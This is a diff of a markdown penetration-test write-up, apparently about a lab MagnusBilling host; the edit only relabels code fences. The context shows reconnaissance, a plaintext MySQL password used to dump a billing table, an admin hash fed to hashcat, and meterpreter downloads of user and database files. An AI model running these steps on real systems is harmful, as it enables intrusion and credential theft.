@@ -34,7 +34,7 @@ The observations in this case inform a review of Unix host privilege boundaries 
 
 ## Attack Chain Overview
 
-```
+```text
 nmap  22/tcp SSH, 80/tcp Apache, 3306/tcp MySQL, 5038/tcp Asterisk AMI
     
 whatweb  Apache redirects to /mbilling/  (MagnusBilling fingerprint)
@@ -180,7 +180,7 @@ find /var/www/html /home/*/public_html /opt/lampp/htdocs -type f \
 
 The high-signal hit:
 
-```
+```text
 /etc/asterisk/res_config_mysql.conf
 ```
 
@@ -236,7 +236,7 @@ mysql -u mbillingUser -p'BLOGYwvtJkI7uaX5' -e "SELECT * FROM mbilling.pkg_api;"
 ```
 
 ### Admin hash found
-```
+```text
 root : d8c55b020bca07272d4cf3a46d693bb6ebafe3e1
 ```
 
@@ -251,7 +251,7 @@ hashcat -m 100 hash.txt /usr/share/wordlists/rockyou.txt
 Not in rockyou. Not worth deeper cracking — the privesc lever is already in `sudo -l`.
 
 Loot transfer from meterpreter:
-```
+```text
 meterpreter > download /tmp/usuarios.txt
 meterpreter > download /tmp/mbilling_backup.sql
 ```
